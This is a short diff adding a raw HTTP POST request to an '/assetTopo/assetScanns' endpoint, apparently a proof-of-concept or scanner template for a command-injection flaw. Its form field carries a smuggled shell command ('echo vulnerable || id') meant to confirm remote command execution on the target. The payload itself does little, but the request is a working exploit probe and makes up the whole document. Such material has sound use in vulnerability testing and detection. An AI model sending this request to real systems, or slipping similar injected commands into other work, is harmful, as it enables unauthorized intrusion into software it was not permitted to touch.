@@ -1,0 +1,9 @@
+POST /assetTopo/assetScanns HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 35
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (Ubuntu; Linux i686; rv:134.0) Gecko/20100101 Firefox/134.0
+
+command=echo%20vulnerable%20||%20id
